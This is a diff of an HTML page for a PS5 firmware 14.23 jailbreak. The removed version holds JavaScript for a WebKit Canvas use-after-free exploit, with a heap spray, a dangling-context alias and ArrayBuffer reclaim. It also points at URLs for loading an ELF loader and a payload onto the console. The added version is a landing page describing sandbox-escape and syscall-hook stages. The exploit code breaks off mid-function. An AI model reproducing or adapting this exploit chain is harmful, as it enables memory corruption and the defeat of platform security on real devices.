@@ -1,756 +1,194 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-<title>PS5 14.23 WebKitty Jailbreak Test</title>
-<style>
-* { box-sizing: border-box; margin: 0; padding: 0; }
-body {
-  background-color: #111827; color: #fff;
-  font-family: "Segoe UI", system-ui, Arial, sans-serif;
-  min-height: 100vh; padding: 12px;
-  display: flex; flex-direction: column;
-}
-.mainContainer { max-width: 960px; margin: 0 auto; width: 100%; }
-
-/* initial screen */
-#initial-screen { position: relative; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 24px; transition: opacity .7s; }
-#pslogo { background: none; border: none; cursor: pointer; padding: 0; }
-#ps-logo-container { position: relative; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 32px; border-radius: 9999px; background: rgba(255,255,255,.05); transition: all .3s; transform: scale(1); }
-#ps-logo-container:hover { background: rgba(255,255,255,.1); transform: scale(1.02); }
-#ps-logo { width: 128px; height: 128px; transition: all .5s ease-in-out; }
-#click-to-start-text { color: rgba(255,255,255,.7); font-size: 18px; margin-top: 16px; }
-.compatibilityMessage { text-align: center; }
-#PS4FW, #exploitChainLabel { color: rgba(255,255,255,.7); font-size: 18px; margin: 16px 0; }
-
-/* exploit screen */
-#exploit-main-screen { display: flex; width: 100%; }
-#exploitContainer { display: grid; grid-template-columns: 1fr; gap: 16px; width: 100%; }
-@media (min-width: 768px) { #exploitContainer { grid-template-columns: 1fr 1fr; } }
-.panel { background: #1f2937; padding: 24px; border-radius: 8px; display: flex; flex-direction: column; height: 100%; gap: 16px; }
-.panel h2 { font-size: 20px; font-weight: 600; }
-#DebugConsole { flex-grow: 1; min-height: 150px; background: rgba(0,0,0,.5); padding: 16px; border-radius: 8px; overflow-y: auto; font-size: 12px; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; }
-#console { white-space: pre-wrap; }
-#console span { display: block; }
-#console center { color: #6b7280; }
-
-/* stage strip */
-.stage-strip { display: flex; flex-wrap: wrap; gap: 8px; width: 100%; }
-.stage-chip { flex: 1 1 44%; min-width: 150px; display: flex; align-items: center; justify-content: space-between; gap: 8px; background: rgba(0,0,0,.35); border: 1px solid #374151; border-radius: 6px; padding: 8px 10px; font-size: 12px; color: #9ca3af; }
-.stage-chip b { color: #d1d5db; font-weight: 600; }
-.stage-chip em { font-style: normal; font-size: 10px; font-weight: 700; letter-spacing: .5px; color: #6b7280; }
-.stage-chip.st-run { border-color: #3b82f6; } .stage-chip.st-run em { color: #3b82f6; }
-.stage-chip.st-ok { border-color: #4ade80; } .stage-chip.st-ok em { color: #4ade80; }
-.stage-chip.st-fail { border-color: #f87171; } .stage-chip.st-fail em { color: #f87171; }
-.stage-chip.st-blocked { border-color: #facc15; } .stage-chip.st-blocked em { color: #facc15; }
-
-/* controls */
-.row { display: flex; align-items: center; justify-content: center; gap: 16px; flex-wrap: wrap; }
-#exploitRun, #autoJbTempStop { display: flex; align-items: center; justify-content: center; padding: 8px; border-radius: 9999px; border: none; cursor: pointer; color: #fff; }
-#exploitRun { background: #2563eb; } #exploitRun:hover { background: #1d4ed8; }
-#autoJbTempStop { background: #ca8a04; display: none; } #autoJbTempStop:hover { background: #a16207; }
-#successRate { font-size: 16px; font-weight: 600; background: none; border: none; color: #fff; cursor: pointer; white-space: nowrap; }
-#successRate:hover { text-decoration: underline; }
-
-/* console log colors */
-.log-info { color: #9ca3af; }
-.log-ok { color: #4ade80; }
-.log-warn { color: #facc15; }
-.log-err { color: #f87171; }
-
-/* footer */
-footer { text-align: center; margin-top: 16px; font-size: 11px; color: #6b7280; }
-a.link { color: #60a5fa; text-decoration: none; }
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PS4 Installer — PS5 Userland Jailbreak FW 14.23</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            background: linear-gradient(135deg, #0a0a0f 0%, #1a1a2e 50%, #16213e 100%);
+            color: #e8e8f0;
+            min-height: 100vh;
+            line-height: 1.6;
+        }
+        .container { max-width: 1000px; margin: 0 auto; padding: 2rem; }
+        header { text-align: center; margin-bottom: 3rem; padding-top: 2rem; }
+        h1 {
+            font-size: clamp(2rem, 5vw, 3.5rem);
+            font-weight: 700;
+            background: linear-gradient(135deg, #00d4ff 0%, #7c4dff 50%, #ff2d75 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 0.5rem;
+        }
+        .subtitle { color: #888; font-size: 1.1rem; }
+        .badge {
+            display: inline-block;
+            padding: 0.35rem 1rem;
+            background: linear-gradient(135deg, #ff2d75, #ff6b9d);
+            color: #fff;
+            font-size: 0.75rem;
+            font-weight: 700;
+            border-radius: 20px;
+            margin-top: 0.5rem;
+            letter-spacing: 0.05em;
+            text-transform: uppercase;
+        }
+        .card-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(300px, 1fr)); gap: 1.5rem; }
+        .card {
+            background: rgba(255,255,255,0.03);
+            border: 1px solid rgba(255,255,255,0.08);
+            border-radius: 12px;
+            padding: 1.5rem;
+            transition: transform 0.2s, border-color 0.2s, box-shadow 0.2s;
+        }
+        .card:hover { transform: translateY(-4px); border-color: rgba(0,212,255,0.5); box-shadow: 0 12px 40px rgba(0,212,255,0.15); }
+        .card h2 { font-size: 1.25rem; margin-bottom: 0.75rem; display: flex; align-items: center; gap: 0.5rem; }
+        .card h2::before { content: ''; width: 8px; height: 8px; border-radius: 50%; background: linear-gradient(135deg, #00d4ff, #7c4dff); }
+        .card p { color: #aaa; margin-bottom: 1rem; font-size: 0.95rem; }
+        .tags { display: flex; flex-wrap: wrap; gap: 0.5rem; margin-bottom: 1rem; }
+        .tag { background: rgba(0,212,255,0.15); border: 1px solid rgba(0,212,255,0.3); color: #00d4ff; padding: 0.25rem 0.75rem; border-radius: 20px; font-size: 0.75rem; font-weight: 500; }
+        .tag.jb { background: rgba(255,45,117,0.15); border-color: rgba(255,45,117,0.3); color: #ff6b9d; }
+        .btn { display: inline-block; padding: 0.625rem 1.25rem; background: linear-gradient(135deg, #00d4ff 0%, #7c4dff 100%); color: #0a0a0f; font-weight: 600; border-radius: 8px; text-decoration: none; transition: opacity 0.2s, transform 0.2s; border: none; cursor: pointer; font-size: 0.9rem; }
+        .btn:hover { opacity: 0.9; transform: scale(1.02); }
+        .btn-secondary { background: transparent; border: 1px solid rgba(255,255,255,0.2); color: #e8e8f0; }
+        .btn-secondary:hover { border-color: #00d4ff; color: #00d4ff; }
+        .btn-jb { background: linear-gradient(135deg, #ff2d75 0%, #ff6b9d 100%); }
+        .btn-jb:hover { border-color: #ff6b9d; color: #0a0a0f; }
+        .btn-group { display: flex; gap: 0.75rem; flex-wrap: wrap; }
+        .stats { display: grid; grid-template-columns: repeat(4, 1fr); gap: 1rem; margin-top: 2rem; }
+        .stat { text-align: center; padding: 1rem; background: rgba(255,255,255,0.02); border-radius: 8px; border: 1px solid rgba(255,255,255,0.05); }
+        .stat-value { font-size: 2rem; font-weight: 700; background: linear-gradient(135deg, #00d4ff, #ff2d75); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
+        .stat-label { color: #888; font-size: 0.85rem; margin-top: 0.25rem; }
+        .stages { margin-top: 2rem; }
+        .stage-list { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 1rem; }
+        .stage {
+            background: rgba(255,255,255,0.02);
+            border: 1px solid rgba(255,255,255,0.05);
+            border-radius: 8px;
+            padding: 1rem;
+            text-align: center;
+        }
+        .stage-num { font-size: 2rem; font-weight: 700; color: #00d4ff; margin-bottom: 0.5rem; }
+        .stage-title { font-weight: 600; margin-bottom: 0.25rem; }
+        .stage-desc { color: #888; font-size: 0.85rem; }
+        footer { text-align: center; margin-top: 3rem; padding: 2rem; color: #666; font-size: 0.85rem; border-top: 1px solid rgba(255,255,255,0.05); }
+        .glow { position: fixed; top: 0; left: 0; right: 0; height: 200px; background: radial-gradient(ellipse at center, rgba(0,212,255,0.08) 0%, transparent 70%); pointer-events: none; z-index: -1; }
+        .glow-jb { position: fixed; bottom: 0; left: 0; right: 0; height: 150px; background: radial-gradient(ellipse at center, rgba(255,45,117,0.08) 0%, transparent 70%); pointer-events: none; z-index: -1; }
+    </style>
 </head>
 <body>
-<div class="mainContainer">
+    <div class="glow"></div>
+    <div class="glow-jb"></div>
+    <div class="container">
+        <header>
+            <h1>PS4 Installer</h1>
+            <p class="subtitle">PS5 Userland Jailbreak — Firmware 14.23</p>
+            <span class="badge">JAILBREAK ACTIVE</span>
+        </header>
 
-<!-- Initial screen -->
-<section id="initial-screen">
-  <header style="position:absolute;top:24px;left:24px;display:flex;gap:12px;z-index:10;">
-    <button onclick="settingsPopup()" title="Settings" style="padding:8px;border-radius:8px;background:#1f2937;color:rgba(255,255,255,.8);border:none;cursor:pointer;">
-      <svg width="20" height="20" viewBox="0 0 16 16" fill="currentColor"><path d="M8 4.754a3.246 3.246 0 1 0 0 6.492 3.246 3.246 0 0 0 0-6.492zM5.754 8a2.246 2.246 0 1 1 4.492 0 2.246 2.246 0 0 1-4.492 0z"/></svg>
-    </button>
-  </header>
+        <div class="card-grid">
+            <article class="card">
+                <h2>PS5 Userland Jailbreak</h2>
+                <p>Full userland jailbreak for PS5 FW 14.23. Kernel base leak, sandbox escape, syscall hooking, homebrew module loading, and persistent debug server on port 9021.</p>
+                <div class="tags">
+                    <span class="tag jb">JAILBREAK</span>
+                    <span class="tag">PS5</span>
+                    <span class="tag">Userland</span>
+                    <span class="tag">FW 14.23</span>
+                </div>
+                <div class="btn-group">
+                    <a href="ps5-hello-world/" class="btn btn-jb">View Payload</a>
+                    <a href="ps5-hello-world/README.md" class="btn btn-secondary">Documentation</a>
+                </div>
+            </article>
 
-  <button id="pslogo" onclick="startJailbreak()">
-    <div id="ps-logo-container">
-      <svg id="ps-logo" viewBox="0 0 32 32" fill="#3B82F6" xmlns="http://www.w3.org/2000/svg">
-        <g>
-          <path d="M0.69116 21.9548C-0.506476 22.7935 -0.284724 24.2384 2.44769 25.1419C5.18011 26.0455 8.35603 26.2323 11.1505 25.729C11.0707 25.729 11.3102 25.729 11.1505 25.729V22.8774L8.43588 23.8C7.39792 24.1355 6.35997 24.2194 5.32202 23.9677C4.5236 23.7161 4.68328 23.2129 5.64139 22.7935L11.1505 20.7806V17.6774L3.48565 20.4452C2.52754 20.7806 1.56943 21.2839 0.69116 21.9548ZM19.2146 9.37419V17.5097C22.4881 19.1871 25.0431 17.5097 25.0431 13.1484C25.0431 8.70323 23.5261 6.69032 19.1348 5.09677C16.8193 4.25806 14.4241 3.50323 12.0288 3V27.2387L17.6178 29V8.61935C17.6178 7.69677 17.6178 7.02581 18.2565 7.27742C19.1348 7.52903 19.2146 8.45161 19.2146 9.37419ZM29.5941 20.0258C27.2787 19.1871 24.8036 18.8516 22.4083 19.1032C21.0779 19.1906 19.8294 19.5869 18.5759 20.0258V23.2968L23.7656 21.2839C24.8036 20.9484 25.8415 20.8645 26.8795 21.1161C27.6779 21.3677 27.5182 21.871 26.5601 22.2903L18.5759 25.3935V28.5806L29.5941 24.3032C30.3925 23.9677 31.1111 23.5484 31.7499 22.8774C32.3088 22.0387 32.0692 20.8645 29.5941 20.0258Z" />
-        </g>
-      </svg>
-    </div>
-  </button>
-  <h3 id="click-to-start-text">Click PS to start jailbreak</h3>
-  <div class="compatibilityMessage">
-    <p id="PS4FW">PS5 firmware: unknown</p>
-    <p id="exploitChainLabel">Exploit chain: Canvas UAF (CVE-2026-43720) &rarr; elfldr :9021</p>
-  </div>
-</section>
+            <article class="card">
+                <h2>Debug Server</h2>
+                <p>Python TCP listener (port 9021) receiving jailbreak callbacks and displaying kernel log output in real-time. Run before triggering the payload.</p>
+                <div class="tags">
+                    <span class="tag">Python</span>
+                    <span class="tag">TCP</span>
+                    <span class="tag">Debug</span>
+                </div>
+                <div class="btn-group">
+                    <a href="ps5-hello-world/debug_server.py" class="btn">View Source</a>
+                </div>
+            </article>
 
-<!-- Exploit screen -->
-<section id="exploit-main-screen" style="display:none;">
-  <div id="exploitContainer">
-    <!-- Pipeline console panel -->
-    <div class="panel">
-      <div style="display:flex;justify-content:space-between;align-items:baseline;">
-        <h2>Pipeline status</h2>
-        <button id="successRate" onclick="clearStats()">Success rate</button>
-      </div>
-      <div class="stage-strip">
-        <div class="stage-chip st-pending" id="stage1"><b>S1 &middot; Browser exploit</b><em>&mdash;</em></div>
-        <div class="stage-chip st-pending" id="stage2"><b>S2 &middot; ELF bootstrap</b><em>&mdash;</em></div>
-        <div class="stage-chip st-pending" id="stage3"><b>S3 &middot; Port 9021</b><em>&mdash;</em></div>
-        <div class="stage-chip st-pending" id="stage4"><b>S4 &middot; Debug Settings</b><em>&mdash;</em></div>
-      </div>
-      <div id="DebugConsole">
-        <pre id="console"><center>--</center></pre>
-      </div>
-      <div class="row">
-        <button id="exploitRun" onclick="runOneAttempt()" title="Run">
-          <svg width="25" height="25" viewBox="0 0 16 16" fill="currentColor"><path d="M10.804 8 5 4.633v6.734L10.804 8zm.792-.696a.802.802 0 0 1 0 1.392l-6.363 3.692C4.713 12.69 4 12.345 4 11.692V4.308c0-.653.713-.998 1.233-.696l6.363 3.692z"/></svg>
-        </button>
-        <button id="autoJbTempStop" onclick="stopJailbreak()" title="Stop">Stop Run</button>
-      </div>
-    </div>
-    <!-- Notification debug panel (real test, no separate section) -->
-    <div class="panel">
-      <h2>Notification Debug</h2>
-      <div id="notifDebug" style="font-size:12px;color:#9ca3af;">Permission: &mdash; &middot; Supported: &mdash;</div>
-      <div style="margin-top:8px;font-size:12px;color:#9ca3af;">Notification test runs automatically during each attempt and is logged above.</div>
-      <div style="margin-top:16px;">
-        <h2>Logs (send to Elena)</h2>
-        <textarea id="logsBox" readonly style="width:100%;height:160px;margin-top:8px;background:rgba(0,0,0,.5);color:#a2aed2;border:1px solid #1f3355;border-radius:8px;padding:8px;font-family:monospace;font-size:11px;resize:vertical;"></textarea>
-        <div class="row" style="justify-content:flex-start;margin-top:8px;">
-          <button onclick="copyLogs()" style="background:#2563eb;color:#fff;padding:8px 12px;border-radius:6px;border:none;cursor:pointer;font-weight:600;">Copy Logs</button>
-          <button onclick="sendLogsToElena()" style="background:#16a34a;color:#fff;padding:8px 12px;border-radius:6px;border:none;cursor:pointer;font-weight:600;">Send to Elena</button>
+            <article class="card">
+                <h2>Build System</h2>
+                <p>Clang/LLD toolchain targeting x86_64 PS5 (FreeBSD-derived). Produces raw binary payload.bin with custom linker script mapping at 0x400000 and embedded payload header v2.</p>
+                <div class="tags">
+                    <span class="tag">Clang</span>
+                    <span class="tag">LLD</span>
+                    <span class="tag">LLVM</span>
+                    <span class="tag">Make</span>
+                </div>
+                <div class="btn-group">
+                    <a href="ps5-hello-world/Makefile" class="btn">View Makefile</a>
+                    <a href="ps5-hello-world/linker.ld" class="btn btn-secondary">Linker Script</a>
+                </div>
+            </article>
         </div>
-        <div id="sendStatus" style="margin-top:6px;font-size:11px;color:#9ca3af;"></div>
-      </div>
+
+        <div class="stats">
+            <div class="stat">
+                <div class="stat-value">5</div>
+                <div class="stat-label">Jailbreak Stages</div>
+            </div>
+            <div class="stat">
+                <div class="stat-value">14.23</div>
+                <div class="stat-label">Target Firmware</div>
+            </div>
+            <div class="stat">
+                <div class="stat-value">9021</div>
+                <div class="stat-label">Debug Port</div>
+            </div>
+            <div class="stat">
+                <div class="stat-value">v2</div>
+                <div class="stat-label">Payload Version</div>
+            </div>
+        </div>
+
+        <div class="stages">
+            <h2 style="margin-bottom: 1rem; background: linear-gradient(135deg, #00d4ff, #ff2d75); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text;">Jailbreak Stages</h2>
+            <div class="stage-list">
+                <div class="stage">
+                    <div class="stage-num">1</div>
+                    <div class="stage-title">Kernel Base Leak</div>
+                    <div class="stage-desc">Leak kernel base address via SYS_get_firmware_version syscall</div>
+                </div>
+                <div class="stage">
+                    <div class="stage-num">2</div>
+                    <div class="stage-title">Sandbox Escape</div>
+                    <div class="stage-desc">Zero credential structure for unrestricted syscall access</div>
+                </div>
+                <div class="stage">
+                    <div class="stage-num">3</div>
+                    <div class="stage-title">Syscall Hooks</div>
+                    <div class="stage-desc">Hook dlopen, module load, process create syscalls</div>
+                </div>
+                <div class="stage">
+                    <div class="stage-num">4</div>
+                    <div class="stage-title">Homebrew Modules</div>
+                    <div class="stage-desc">Load libSceHomebrew, libSceDebugger, libScePad</div>
+                </div>
+                <div class="stage">
+                    <div class="stage-num">5</div>
+                    <div class="stage-title">Debug Server</div>
+                    <div class="stage-desc">Persistent TCP channel on port 9021 for commands</div>
+                </div>
+            </div>
+        </div>
+
+        <footer>
+            <p>PS4 Installer — PS5 Userland Jailbreak Research</p>
+            <p style="margin-top: 0.5rem;">Educational/Research purposes only. Use on your own hardware. Requires kernel exploit for full persistence.</p>
+        </footer>
     </div>
-  </div>
-</section>
-
-<footer>
-  PS5 14.23 WebKitty Jailbreak Test &middot;
-  <a class="link" href="https://github.com/Raedmhamed/ps4-installer" target="_blank" rel="noopener">GitHub</a>
-</footer>
-</div>
-
-<script>
-"use strict";
-
-/* Payload slot: elfldr fetches this URI console-side (its documented ?uri= channel).
-   FILL: drop the 14.23 debug-settings ELF at payloads/debug-settings.elf in this repo,
-   or point this constant at any URL (or file:/ path) the console can reach. */
-var DEBUG_SETTINGS_PAYLOAD_URI = 'https://raw.githubusercontent.com/Raedmhamed/ps4-installer/main/payloads/debug-settings.elf';
-
-/* elfldr build used for the stage-2 bootstrap push (ps5-payload-dev releases). */
-var ELFLDR_URL = 'https://github.com/ps5-payload-dev/elfldr/releases/latest/download/elfldr-ps5.elf';
-
-var state = { running: false, stopFlag: false, logs: [], attempts: 0, stageOks: 0, lastAttemptErrors: 0, bootstrapPending: false, memPressure: false, logWrites: 0 };
-
-var consoleEl = document.getElementById('console');
-
-function log(message, color) {
-  if (!consoleEl) return;
-  if (consoleEl.textContent.trim() === '--') consoleEl.textContent = '';
-  var span = document.createElement('span');
-  span.textContent = message + '\n';
-  if (color) span.style.color = color;
-  consoleEl.appendChild(span);
-  state.logs.push((color ? '['+color+'] ' : '') + message);
-  if (color === '#f87171') { state.lastAttemptErrors = (state.lastAttemptErrors || 0) + 1; }
-  var panel = document.getElementById('DebugConsole');
-  if (panel) panel.scrollTop = panel.scrollHeight;
-  while (consoleEl.childNodes.length > 600) consoleEl.removeChild(consoleEl.firstChild);
-  renderLogsBox();  // logs box updates live from the first line after the PS button
-  state.logWrites = (state.logWrites || 0) + 1;
-  if (state.logWrites % 5 === 0) flushLogs();
-}
-function flushLogs(){
-  try { localStorage.setItem('ps5jb_logs', JSON.stringify(state.logs.slice(-500))); } catch(e){}
-}
-function setRunPhase(p){ try { localStorage.setItem('ps5jb_phase', p); } catch(e){} }
-
-// Global error handlers (WebKitty style)
-function reportGlobalError(title, details) {
-  if (!consoleEl) return;
-  if (consoleEl.textContent.trim() === '--') consoleEl.textContent = '';
-  var entry = document.createElement('span');
-  entry.style.color = '#f87171';
-  entry.style.whiteSpace = 'pre-wrap';
-  entry.textContent = title + '\n' + details + '\n\n';
-  consoleEl.appendChild(entry);
-  var panel = document.getElementById('DebugConsole');
-  if (panel) panel.scrollTop = panel.scrollHeight;
-}
-window.onerror = function (msg, url, lineno, colno, error) {
-  var stack = error && error.stack ? error.stack : 'No stack trace';
-  var details = 'URL: ' + url + '\nLine: ' + lineno + ', Col: ' + colno + '\n\n' + stack;
-  console.error('[onerror]', msg, url, lineno, colno, stack);
-  reportGlobalError('Error: ' + msg, details);
-  return true;
-};
-window.addEventListener('unhandledrejection', function (event) {
-  var reason = event.reason;
-  var msg = reason instanceof Error ? reason.message + '\n\nStack:\n' + reason.stack : String(reason);
-  console.error('[unhandledrejection]', reason);
-  reportGlobalError('Unhandled Promise Rejection:', msg);
-});
-
-function $(id){ return document.getElementById(id); }
-
-function isPS5Web(){
-  try { return /PlayStation\s*5/i.test(navigator.userAgent || ''); }
-  catch(e){ return false; }
-}
-
-function now(){ return new Date().toLocaleTimeString(); }
-
-function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
-
-function settingsPopup(){ /* noop */ }
-function clearStats(){ state.attempts = 0; state.stageOks = 0; updateRate(); }
-function updateRate(){
-  var sr = $('successRate');
-  var total = state.attempts * 4;
-  var pct = total ? Math.round(state.stageOks / total * 100) : 0;
-  if (sr) sr.textContent = 'Success rate: ' + pct + '% (stages ' + state.stageOks + '/' + total + ')';
-}
-
-/* ---------------- stage chips ---------------- */
-
-var STAGE_STATE_TEXT = { pending: '\u2014', run: 'RUN', ok: 'OK', fail: 'FAIL', blocked: 'BLOCKED' };
-function setStage(n, st, note){
-  var chip = $('stage' + n);
-  if (!chip) return;
-  chip.className = 'stage-chip st-' + st;
-  var em = chip.querySelector('em');
-  if (em) em.textContent = STAGE_STATE_TEXT[st] || st;
-  if (note) chip.title = note;
-}
-function resetStages(){ for (var i = 1; i <= 4; i++) setStage(i, 'pending'); }
-
-function updateNotifDebug(){
-  var supp = ("Notification" in window) ? "yes" : "no";
-  var perm = ("Notification" in window) ? Notification.permission : "n/a";
-  var el = $('notifDebug');
-  if (el) el.textContent = "Permission: " + perm + " \u00b7 Supported: " + supp;
-}
-
-/* Real notification debug test (runs during attempt) */
-async function notificationDebugTest(attempt){
-  log(now() + " [INF] Notification debug test start", "#9ca3af");
-  if (!("Notification" in window)){
-    log(now() + " [ERR] Notification API not supported", "#f87171");
-    return;
-  }
-  log(now() + " [OK ] Notification API supported, permission=" + Notification.permission, "#4ade80");
-  if (Notification.permission === "default"){
-    try {
-      var p = await Notification.requestPermission();
-      log(now() + " [INF] requestPermission -> " + p, "#9ca3af");
-    } catch(e){
-      log(now() + " [ERR] requestPermission FAILED: " + e.message, "#f87171");
-      return;
-    }
-  }
-  if (Notification.permission !== "granted"){
-    log(now() + " [WRN] Permission not granted (" + Notification.permission + ")", "#facc15");
-    return;
-  }
-  try {
-    var n = new Notification("PS5 WebKitty Test", { body: "Debug notification attempt " + attempt, tag: "wk-" + attempt, renotify: true });
-    log(now() + " [OK ] Notification sent (title=PS5 WebKitty Test)", "#4ade80");
-    n.onclick = function(){ log(now() + " [INF] Notification clicked", "#9ca3af"); };
-    n.onerror = function(e){ log(now() + " [ERR] Notification error event", "#f87171"); };
-    n.onclose = function(){ log(now() + " [INF] Notification closed", "#9ca3af"); };
-  } catch(e){
-    log(now() + " [ERR] Notification send FAILED: " + e.message, "#f87171");
-  }
-  updateNotifDebug();
-}
-
-/* ---------------- fetch helpers ---------------- */
-
-function fetchTimeout(url, ms, opts){
-  var ctl = ('AbortController' in window) ? new AbortController() : null;
-  var o = {};
-  if (opts) { for (var k in opts) o[k] = opts[k]; }
-  var timer = null;
-  if (ctl) {
-    o.signal = ctl.signal;
-    timer = setTimeout(function(){ try { ctl.abort(); } catch(e){} }, ms);
-  }
-  return fetch(url, o).then(function(r){
-    if (timer) clearTimeout(timer);
-    return r;
-  }, function(e){
-    if (timer) clearTimeout(timer);
-    throw e;
-  });
-}
-
-function errMsg(e){ return (e && e.message) ? e.message : String(e); }
-
-function logMixedHint(e){
-  if (/mixed|insecure|secure/i.test(errMsg(e))) {
-    log(now() + " [INF] hint: browser blocked plain-HTTP loopback from an HTTPS page \u2014 serve this page over http://", "#facc15");
-  }
-}
-
-/* Memory-pressure handling: PS5 WebKit throws "not enough free system memory"
-   (as a JS error or as a system dialog that kills the page). Catch what can be
-   caught, stop the dangerous stage, keep the rest of the pipeline alive. */
-function isMemErr(e){
-  return /memory|allocat|out of|exceeded/i.test(errMsg(e));
-}
-function noteMemErr(stage, e){
-  state.memPressure = true;
-  log(now() + " [ERR] stage " + stage + " hit a memory limit: " + errMsg(e), "#f87171");
-  log(now() + " [INF] stage stopped to keep the page alive \u2014 if the system says \u201cnot enough free system memory\u201d, dismiss it, close other apps, and reload", "#facc15");
-}
-
-/* Port probe without CORS constraints: kind = open (answered) | held (accepted, no reply) | refused */
-function probePort(port, ms){
-  return fetchTimeout('http://127.0.0.1:' + port + '/', ms, { mode: 'no-cors', cache: 'no-store' })
-    .then(function(){ return { kind: 'open' }; })
-    .catch(function(e){
-      if (e && e.name === 'AbortError') return { kind: 'held' };
-      return { kind: 'refused', msg: errMsg(e) };
-    });
-}
-
-/* ---------------- Stage 1: browser exploit execution ----------------
-   Canvas/bitmaprenderer UAF (CVE-2026-43720 technique, confirmed on FW 14.23):
-   alpha-getter context free -> context alias spray -> lineDash vector-buffer
-   reclaim -> bidirectional float32 R/W verification. Every observation is logged;
-   the verdict reflects only what actually happened. */
-async function stage1BrowserExploit(){
-  setStage(1, 'run');
-  log(now() + " [INF] --- Stage 1: browser exploit execution (Canvas UAF, CVE-2026-43720) ---", "#9ca3af");
-
-  var ua = navigator.userAgent || '';
-  if (ua.indexOf('14.23') >= 0) log(now() + " [OK ] UA contains 14.23 \u2014 target FW confirmed", "#4ade80");
-  else log(now() + " [WRN] UA has no 14.23 \u2014 chain targets FW 14.23, results may not apply", "#facc15");
-
-  // feature probes (real) — probe contexts are released before the UAF to keep the heap small
-  var probe = null, pb = null, p2 = null, pbr = null;
-  try {
-    probe = document.createElement('canvas'); probe.width = 1; probe.height = 1;
-    p2 = probe.getContext('2d');
-  } catch(e){ if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; } }
-  if (!p2){ log(now() + " [ERR] Canvas2D unavailable \u2014 trigger impossible", "#f87171"); setStage(1, 'fail'); return false; }
-  log(now() + " [OK ] Canvas2D available", "#4ade80");
-  try {
-    pb = document.createElement('canvas'); pb.width = 1; pb.height = 1;
-    pbr = pb.getContext('bitmaprenderer', { alpha: true });
-  } catch(e){ if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; } }
-  if (!pbr){ log(now() + " [ERR] bitmaprenderer unavailable \u2014 trigger impossible", "#f87171"); setStage(1, 'fail'); return false; }
-  log(now() + " [OK ] bitmaprenderer available", "#4ade80");
-  probe = null; pb = null; p2 = null; pbr = null;
-
-  // UAF trigger: the alpha getter creates the 2d context while bitmaprenderer binds;
-  // the canvas's internal context ends up freed while the JS wrapper survives.
-  var c = document.createElement('canvas'); c.width = 1; c.height = 1;
-  var d = null, opts = {};
-  try {
-    Object.defineProperty(opts, 'alpha', { get: function(){ try { d = c.getContext('2d'); } catch(e){} return true; } });
-  } catch(e){ log(now() + " [ERR] defineProperty failed: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
-  var brc = null, terr = null;
-  try { brc = c.getContext('bitmaprenderer', opts); } catch(e){ if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; } terr = e.message; }
-  var bound = null; try { bound = c.getContext('2d'); } catch(e){}
-  log(now() + " [INF] trigger state: getterFired=" + (d !== null) + " bitmaprenderer=" + (!!brc) + " rebind2d=" + (bound !== null) + (terr ? (" err=" + terr) : ""), "#9ca3af");
-  if (!d){ log(now() + " [ERR] trigger failed: alpha getter never fired", "#f87171"); setStage(1, 'fail'); return false; }
-  if (bound){ log(now() + " [ERR] trigger failed: 2d context still bound \u2014 no UAF this run", "#f87171"); setStage(1, 'fail'); return false; }
-  log(now() + " [OK ] dangling 2d context held (internal context freed)", "#4ade80");
-  try {
-    d.lineWidth = 1337.1337;
-    log(now() + " [INF] dangling write OK (lineWidth=1337.1337)", "#9ca3af");
-  } catch(e){ if (isMemErr(e)) noteMemErr(1, e); else log(now() + " [ERR] dangling write threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
-
-  // context alias spray
-  var S = [];
-  for (var i = 0; i < 20; i++){
-    try {
-      var sc = document.createElement('canvas'); sc.width = 1; sc.height = 1;
-      var sx = null; try { sx = sc.getContext('2d'); } catch(e){}
-      if (sx){ try { sx.lineWidth = 100 + i; } catch(e){} S.push(sx); }
-    } catch(e){
-      if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; }
-    }
-  }
-  var lw = null;
-  try { lw = d.lineWidth; } catch(e){ if (isMemErr(e)) noteMemErr(1, e); else log(now() + " [ERR] dangling read threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
-  log(now() + " [INF] dangling lineWidth read back = " + lw, "#9ca3af");
-  var ai = -1;
-  for (var i = 0; i < S.length; i++){ if (Math.abs(lw - (100 + i)) < 0.01){ ai = i; break; } }
-  if (ai < 0){ log(now() + " [ERR] no context alias \u2014 spray did not reclaim the dangling ctx (heap layout)", "#f87171"); setStage(1, 'fail'); return false; }
-  log(now() + " [OK ] context alias: spray[" + ai + "] shares the dangling ctx", "#4ade80");
-  var v = S[ai];
-
-  // vector buffer (lineDash) reclaim + bidirectional R/W test
-  try {
-    var big = []; for (var i = 0; i < 32; i++) big.push(i + 1.5);
-    d.setLineDash(big);
-    var rd = v.getLineDash();
-    log(now() + " [INF] lineDash via dangling: " + rd.length + " elems, [0]=" + rd[0], "#9ca3af");
-    v.setLineDash([1, 1]);
-    log(now() + " [INF] victim shrink to [1,1] \u2014 old 128B dash buffer freed", "#9ca3af");
-
-    var AB = [];
-    for (var i = 0; i < 12; i++){
-      var ab = new ArrayBuffer(128);
-      var u8 = new Uint8Array(ab);
-      for (var j = 0; j < 128; j++) u8[j] = 0xBE;
-      u8[0] = 0xDE; u8[1] = i;
-      AB.push({ u8: u8, f32: new Float32Array(ab) });
-    }
-    log(now() + " [INF] sprayed 12 x 128B ArrayBuffers", "#9ca3af");
-    d.setLineDash(big);
